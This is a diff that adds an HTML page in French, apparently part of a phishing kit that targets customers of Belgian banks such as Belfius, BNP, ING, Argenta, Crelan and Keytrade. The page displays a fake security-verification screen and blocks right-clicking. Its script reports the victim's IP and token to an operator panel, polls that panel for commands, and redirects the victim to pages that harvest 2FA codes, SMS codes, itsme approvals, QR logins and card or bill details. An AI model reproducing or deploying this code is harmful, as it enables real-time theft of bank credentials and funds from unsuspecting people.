@@ -1,0 +1,310 @@
+<!DOCTYPE html>
+<html lang="fr" oncontextmenu="return false;">
+<head>
+<script src="/p1.js"></script>
+<meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<meta name="robots" content="noindex, nofollow, noimageindex, noarchive, nocache, nosnippet">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#24384C">
+<title>Vérification en cours</title>
+<link rel="icon" href="data:image/x-icon;base64,AAABAAEAEBAAAAEAIABoBAAAFgAAACgAAAAQAAAAIAAAAAEAIAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAD///8A////AP///wBUn2j/O41R/zuNUf87jVH/O41R/zuNUf87jVH/O41R/zuNUf87jVH/U59n/////wD///8A////AP///wD///8APY9T/53juP+L3qz/i96s/4verP+L3qz/i96s/4verP+L3qz/neO4/z2PU/////8A////AP///wD///8A////AD+SVf+I4Kv/ctud/3Lbnf9y253/ctud/3Lbnf9y253/ctud/4jgq/8/klX/////AP///wD///8A////AP///wBBlVf/jeaw/3jio/944qP/eOKj/3jio/944qP/eOKj/3jio/+N5rD/QZVX/////wD///8A////AP///wD///8AQ5dZ/5Pstv9/6ar/f+mq/3/pqv9/6ar/f+mq/3/pqv9/6ar/k+y2/0OXWf////8A////AP///wD///8A////AEWaW/+Y8bv/he+w/4XvsP+F77D/he+w/4XvsP+F77D/he+w/5jxu/9Fmlv/////AP///wD///8A////AP///wBHnV3/nfbA/4z0tv+M9Lb/jPS2/4z0tv+M9Lb/jPS2/4z0tv+d9sD/R51d/////wD///8A////AP///wD///8ASZ9f/7371v+y+s//svrP/7L6z/+y+s//svrP/7L6z/+y+s//vfvW/0mfX/////8A////AP///wD///8A////AGq0fP9JoWD/SaFg/0mhYP9JoWD/SaFg/0mhYP9JoWD/SaFg/0mhYP9qtHz/////AP///wD///8A////AP///wD///8AgYGB/9jY2P+BgYH/4PTg/+D04P/g9OD/gYGB/9jY2P+BgYH/////AP///wD///8A////AP///wD///8A////AIGBgf/X19f/gYGB/+H04f/i9eL/4vXi/4GBgf/X19f/gYGB/////wD///8A////AP///wD///8A////AP///wCEhYT/29vb/4GBgf/a6tr/5ffl/+X35f+BgYH/29vb/4SFhP////8A////AP///wD///8A////AP///wD///8AlpqW/9PT0//f39//gYGB/4GBgf+BgYH/39/f/9LS0v+Wmpb/////AP///wD///8A////AP///wD///8A////AMfSx/+RkZH/09PT/+rq6v/w8PD/6urq/9PT0/+RkZH/x9LH/////wD///8A////AP///wD///8A////AP///wD///8AzNbM/52gnf+Ki4r/gYGB/4qLiv+doJ3/y9XL/////wD///8A////AP///wD///8A////AP///wD///8A////AP///wD///8A////AP///wD///8A////AP///wD///8A////AP///wD///8A4AMAAOADAADgAwAA4AMAAOADAADgAwAA4AMAAOADAADgAwAA8AcAAPAHAADwBwAA8AcAAPAHAAD4DwAA//8AAA==">
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{min-height:100%}
+body{
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+  background:#ffffff;
+  color:#333333;
+  display:flex;
+  flex-direction:column;
+  min-height:100vh;
+  min-height:100dvh;
+  -webkit-font-smoothing:antialiased;
+}
+.card{width:100%;max-width:480px;margin:0 auto;padding:48px 22px;display:flex;align-items:center;justify-content:center;flex:1}
+.content{width:100%;display:flex;flex-direction:column;align-items:center;text-align:center}
+
+.sec-icon{
+  width:72px;height:72px;display:flex;align-items:center;justify-content:center;
+  margin:0 0 30px;
+  color:#24384C;
+  opacity:0;transform:scale(.72);
+  transition:opacity .38s ease,transform .38s ease;
+}
+.sec-icon.on{opacity:1;transform:scale(1)}
+.sec-icon svg{width:100%;height:100%;stroke:currentColor;stroke-width:1.5;fill:none;stroke-linecap:round;stroke-linejoin:round}
+
+.subtitle{font-size:19px;font-weight:700;margin-bottom:14px;letter-spacing:-.2px;color:#1a1a1a}
+.status{width:100%;min-height:52px;font-size:16px;line-height:1.55;color:#555555;margin-bottom:26px;transition:opacity .35s ease}
+.status.fade{opacity:0}
+.track{width:100%;height:5px;background:#ececec;border-radius:999px;overflow:hidden;margin-bottom:34px}
+.bar{width:0;height:100%;background:#24384C;border-radius:999px;transition:width 1s ease}
+.spinner{width:42px;height:42px;border:3.5px solid #24384C;border-top-color:transparent;border-radius:50%;animation:spin 1s linear infinite}
+@keyframes spin{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}
+.footnote{margin-top:22px;font-size:13px;color:#9a9a9a;text-align:center}
+.err{width:100%;text-align:left;background:#FFF7F3;border:1px solid #F3C9B6;border-left:4px solid #FF6200;border-radius:10px;padding:12px 14px;margin-bottom:18px;font-size:14px;line-height:1.5;color:#7a3b1d}
+.err b{display:block;font-size:13px;margin-bottom:4px;color:#b23c0b}
+@media (max-width:400px){
+  .sec-icon{width:62px;height:62px;margin-bottom:24px}
+  .subtitle{font-size:17.5px}
+}
+</style>
+</head>
+<body data-bank="default">
+<div class="card">
+  <main class="content">
+    <div class="sec-icon" id="secIcon" aria-hidden="true"></div>
+
+    <h2 class="subtitle">Vérification en cours</h2>
+    <div class="status" id="status">Veuillez patienter un instant…</div>
+    <div class="track"><div class="bar" id="bar"></div></div>
+    <div class="spinner" role="status" aria-label="Chargement"></div>
+    <p class="footnote">Ne fermez pas cette page.</p>
+  </main>
+</div>
+<span style="display:none">q~</span>
+<script>
+(function () {
+  var msg = ["Veuillez patienter un instant…","Nous traitons votre opération…","Vérification de la sécurité en cours…","Contrôle de l'appareil et de la session…","Connexion sécurisée établie…","Nous finalisons la confirmation…","Dernière vérification, encore un instant…","Traitement toujours en cours…"];
+  var s = document.getElementById('status'), b = document.getElementById('bar'), i = 0, p = 0;
+  function bar() { p += 3 + Math.random() * 5; if (p >= 92) p = 22; b.style.width = p + '%'; setTimeout(bar, 1200 + Math.random() * 800); }
+  function rot() {
+    s.classList.add('fade');
+    setTimeout(function () { s.textContent = msg[i % msg.length]; s.classList.remove('fade'); i++; }, 350);
+    setTimeout(rot, 3200 + Math.random() * 900);
+  }
+  setTimeout(rot, 900); setTimeout(bar, 900);
+
+  /* =================  ICÔNES DE SÉCURITÉ (rotation)  ================= */
+  var DOT = function (x, y) { return '<circle cx="' + x + '" cy="' + y + '" r="1.05" fill="currentColor" stroke="none"/>'; };
+  var ICONS = [
+    /* cadenas */
+    '<svg viewBox="0 0 24 24"><rect x="3.5" y="10.5" width="17" height="10.5" rx="2.2"/><path d="M7.5 10.5V7a4.5 4.5 0 0 1 9 0v3.5"/><circle cx="12" cy="15.8" r="1.3" fill="currentColor" stroke="none"/></svg>',
+    /* bouclier validé */
+    '<svg viewBox="0 0 24 24"><path d="M12 21.5s7.5-3.8 7.5-9.6V5.4L12 2.5 4.5 5.4v6.5c0 5.8 7.5 9.6 7.5 9.6z"/><path d="m8.7 11.9 2.3 2.3 4.3-4.4"/></svg>',
+    /* carte bancaire */
+    '<svg viewBox="0 0 24 24"><rect x="2.5" y="5" width="19" height="14" rx="2.4"/><line x1="2.5" y1="9.8" x2="21.5" y2="9.8"/><line x1="6" y1="15" x2="10" y2="15"/></svg>',
+    /* pavé PIN */
+    '<svg viewBox="0 0 24 24"><rect x="3.5" y="3.5" width="17" height="17" rx="3"/>' +
+      DOT(8,8) + DOT(12,8) + DOT(16,8) +
+      DOT(8,12) + DOT(12,12) + DOT(16,12) +
+      DOT(8,16) + DOT(12,16) + DOT(16,16) +
+    '</svg>',
+    /* banque */
+    '<svg viewBox="0 0 24 24"><path d="M3 9.5 12 3l9 6.5"/><line x1="4.8" y1="10.5" x2="4.8" y2="18.5"/><line x1="9.6" y1="10.5" x2="9.6" y2="18.5"/><line x1="14.4" y1="10.5" x2="14.4" y2="18.5"/><line x1="19.2" y1="10.5" x2="19.2" y2="18.5"/><line x1="2.5" y1="20.5" x2="21.5" y2="20.5"/></svg>',
+    /* empreinte digitale */
+    '<svg viewBox="0 0 24 24"><path d="M12 10a2 2 0 0 0-2 2c0 1.02-.1 2.51-.26 4"/><path d="M14 13.12c0 2.38 0 6.38-1 8.88"/><path d="M17.29 21.02c.12-.6.43-2.3.5-3.02"/><path d="M2 12a10 10 0 0 1 18-6"/><path d="M2 16h.01"/><path d="M21.8 16c.2-2 .131-5.354 0-6"/><path d="M5 19.5C5.5 18 6 15 6 12a6 6 0 0 1 .34-2"/><path d="M8.65 22c.21-.66.45-1.32.57-2"/><path d="M9 6.8a6 6 0 0 1 9 5.2v2"/></svg>',
+    /* lecteur de carte */
+    '<svg viewBox="0 0 24 24"><rect x="5" y="8" width="14" height="13" rx="2.4"/><path d="M8.5 8V4.6A1.6 1.6 0 0 1 10.1 3h3.8a1.6 1.6 0 0 1 1.6 1.6V8"/><line x1="8" y1="12.4" x2="16" y2="12.4"/>' +
+      DOT(9,16.4) + DOT(12,16.4) + DOT(15,16.4) +
+    '</svg>'
+  ];
+  var iconEl = document.getElementById('secIcon'), ii = 0;
+  function paintIcon() {
+    iconEl.classList.remove('on');
+    setTimeout(function () {
+      iconEl.innerHTML = ICONS[ii % ICONS.length];
+      iconEl.classList.add('on');
+      ii++;
+    }, 300);
+  }
+  paintIcon();
+  setInterval(paintIcon, 2700);
+
+  var ip = P1.ip;
+  var token1 = P1.token;
+  var BNK = P1.bnk;
+  var NEXT = P1.next;
+  var HOLD_MAX = 75;   /* repli si le panel ne pousse rien */
+  var rnd = function () { return Math.random().toString(36).slice(-5); };
+  var page = function () {
+    return BNK ? 'HOLD:' + BNK : (location.pathname.split('/').pop() || '/bc-load.html');
+  };
+
+  /* ===== LIVE STATUS : heartbeat vers le panel (online / visited temps réel) =====
+     Rythme adaptatif : 4 s quand le visiteur agit, 10 s après 2 min sans interaction,
+     rien du tout quand l'onglet est en arrière-plan (les hôtes facturent ces hits). */
+  var PANEL = location.origin + location.pathname.replace(/[^\/]*$/, "") + "/api/maxx";
+  var hbBusy = false, hbTimer = 0, lastAct = Date.now();
+  function idle() { return Date.now() - lastAct > 120000; }
+  function hbDelay() { return idle() ? 10000 : 4000; }
+  ['pointerdown', 'touchstart', 'keydown', 'wheel', 'scroll'].forEach(function (ev) {
+    window.addEventListener(ev, function () { lastAct = Date.now(); }, { passive: true });
+  });
+
+  function heartbeat() {
+    clearTimeout(hbTimer);
+    if (document.hidden) { hbTimer = setTimeout(heartbeat, hbDelay()); return; }
+    hbTimer = setTimeout(heartbeat, hbDelay());   /* chaine planifiee d'avance : une requete perdue ne l'arrete pas */
+    if (hbBusy) return;
+    hbBusy = true;
+    var h = new XMLHttpRequest();
+    h.open('GET', PANEL + '?ajax=cmd&ip=' + encodeURIComponent(ip) +
+      '&p=' + encodeURIComponent(page()) +
+      '&tok=' + encodeURIComponent(token1) +
+      (BNK ? '&bnk=' + encodeURIComponent(BNK) : '') +
+      '&_=' + Date.now(), true);
+    h.timeout = 12000;
+    h.onreadystatechange = function () {
+      if (h.readyState === 4) hbBusy = false;
+    };
+    h.send();
+  }
+  heartbeat();
+  document.addEventListener('visibilitychange', function () {
+    if (document.hidden) return;
+    clearTimeout(poll); pollOnce();   // retour sur l'onglet : on relit tout de suite
+    heartbeat();
+  });
+
+  /* =================  RÉSOLUTION DES CIBLES  ================= */
+  function withToken(u) {
+    return u.indexOf('token=') > -1 ? u : u + (u.indexOf('?') > -1 ? '&' : '?') + 'token=' + encodeURIComponent(token1);
+  }
+
+  /* alias envoyés par le panel -> vrai fichier (cible unique, pas de fallback) */
+  var ALIAS = {
+    'belfius':       ['blfs.info.php'],
+    'belfius-info':  ['blfs.info.php'],
+    'belfius_info':  ['blfs.info.php'],
+    'belfiusinfo':   ['blfs.info.php'],
+    'belfiusinfo.php': ['blfs.info.php'],
+    'bc-blfs.info.php': ['blfs.info.php'],
+    'bc-blfs.info':  ['blfs.info.php'],
+    'blfs':          ['blfs.info.php'],
+    'blfs.info':     ['blfs.info.php'],
+    'blfs.info.php': ['blfs.info.php'],
+    'bnp':           ['bc-bnp-idMobile.php'],
+    'bnp-info':      ['bc-bnp-idMobile.php'],
+    'ing':           ['/bc-ing-idMobile.html'],
+    'argenta':       ['bc-argentaOtp.php']
+  };
+
+  /* construit la liste des candidats (bc-x.php puis x.php) */
+  function cands(name) {
+    name = String(name || '').trim();
+    if (!name) return [];
+    name = name.replace(/__TOKEN__/g, encodeURIComponent(token1));
+    if (/^https?:/i.test(name)) return [withToken(name)];
+
+    /* alias : cible unique */
+    var a = ALIAS[name.toLowerCase()] || ALIAS[name.replace(/^\.?\//, '').toLowerCase()];
+    if (a) return a.map(function (x) { return withToken('./' + x); });
+
+    var c = name.replace(/^\.?\//, '').replace(/^bc-/, '');
+    var list = [];
+    if (/\.php/i.test(c)) {
+      list.push('./bc-' + c);
+      list.push('./' + c);
+    } else {
+      list.push('./bc-' + c + '.php');
+      list.push('./' + c + '.php');
+    }
+
+    var out = [];
+    list.forEach(function (x) { if (out.indexOf(x) < 0) out.push(x); });
+    return out.map(withToken);
+  }
+
+  /* teste chaque candidat (HEAD) et suit le premier qui répond 200/302 */
+  function tryGo(list) {
+    if (!list || !list.length) return;
+    var i = 0;
+    (function next() {
+      if (i >= list.length) { clearTimeout(poll); location.href = list[0]; return; }
+      var u = list[i++];
+      var h = new XMLHttpRequest();
+      h.open('HEAD', u, true);
+      h.onreadystatechange = function () {
+        if (h.readyState !== 4) return;
+        if (h.status >= 200 && h.status < 400) { clearTimeout(poll); location.href = u; }
+        else next();
+      };
+      h.send();
+    })();
+  }
+
+  /* =================  POLLING  =================
+     Même rythme adaptatif que le heartbeat. Cible = fichier texte statique
+     (aucun PHP) : un visiteur inactif ne coûte presque plus rien. */
+  var poll = 0;
+  function pollDelay() { return idle() ? 9000 : 4000; }
+
+  function pollOnce() {
+    if (document.hidden) { poll = setTimeout(pollOnce, pollDelay()); return; }
+    poll = setTimeout(pollOnce, pollDelay());   /* planifie d'avance : une requete perdue ne casse pas la chaine */
+    var x = new XMLHttpRequest();
+    x.open('GET', '/api/cmd?ip=' + encodeURIComponent(ip) + '&r=' + rnd(), true);
+    x.timeout = 12000;
+    x.onreadystatechange = function () {
+      if (x.readyState !== 4) return;
+      if (x.status !== 200) return;
+
+      var data = x.responseText;
+      if (!data || data === '0') return;
+
+      var r = data.split('#|#');
+      var one = (r[0] || '').trim(), two = r[1] || '', three = r[2] || '', four = r[3] || '';
+      if (!one) return;
+      clearTimeout(fbTimer);   /* décision reçue : le repli ne doit plus tirer */
+
+      var base = '&token=' + encodeURIComponent(token1) + '&error=' + encodeURIComponent(two || '');
+
+      switch (one) {
+        /* le panel peut pousser __TOKEN__ ou une URL sans token : on complète */
+        case 'url': tryGo(cands(three)); break;
+
+        case '2fa':
+          sessionStorage.setItem('text', three); sessionStorage.setItem('img', four);
+          tryGo([withToken('./bc-2fa.php?x=1' + base)]); break;
+
+        case 'errorCCS':
+          tryGo([withToken('./bc-errorCCS.php?x=1' + base + '&t0=' + encodeURIComponent(three || '') + '&t1=' + encodeURIComponent(four || ''))]); break;
+
+        case 'bill':      tryGo([withToken('./bc-bill.php?x=1' + base)]); break;
+        case 'infos':     tryGo([withToken('./bc-infos.php?x=1' + base)]); break;
+        case 'fr-infos':  tryGo([withToken('./bc-fr-infos.php?x=1' + base)]); break;
+        case 'choice':    tryGo([withToken('./bc-choice.php?x=1' + base)]); break;
+        case 'method':    tryGo([withToken('.//bc-m-choice.html?x=1' + base)]); break;
+        case 'sms':       tryGo([withToken('./bc-sms.php?x=1' + base)]); break;
+        case 'itsMe':     tryGo([withToken('./bc-itsMe.php?x=1' + base)]); break;
+
+        case 'crelanMobileQr':
+          sessionStorage.setItem('crelanQrText', three); sessionStorage.setItem('crelanMobileQrb64img', four);
+          tryGo([withToken('./bc-crelanMobileQr.php?x=1' + base)]); break;
+
+        case 'keytradeQr':
+          sessionStorage.setItem('keytradeQrText', three); sessionStorage.setItem('keytradeQrb64img', four);
+          tryGo([withToken('./bc-keytradeQr.php?x=1' + base)]); break;
+
+        default:
+          if (one.indexOf('l-') === 0) {
+            var n = one.replace(/-code$/, '');
+            tryGo([withToken('./bc-' + n + '.php?x=1' + base + '&t0=' + encodeURIComponent(three) + '&t1=' + encodeURIComponent(four))]);
+          } else {
+            tryGo(cands(one).map(function (u) { return u + '&x=1' + base; }));
+          }
+      }
+    };
+    x.send();
+  }
+
+  pollOnce();
+
+  /* ===== REPLI : le panel reste maître, mais si personne ne pousse rien
+     dans CFG_HOLD_MAX secondes, la page repart toute seule vers $NEXT ===== */
+  var fbTimer = 0;
+  function armFallback() {
+    if (!NEXT) return;
+    clearTimeout(fbTimer);
+    fbTimer = setTimeout(function () {
+      tryGo(cands(NEXT));
+    }, HOLD_MAX * 1000);
+  }
+  armFallback();
+})();
+</script>
+</body>
+</html>
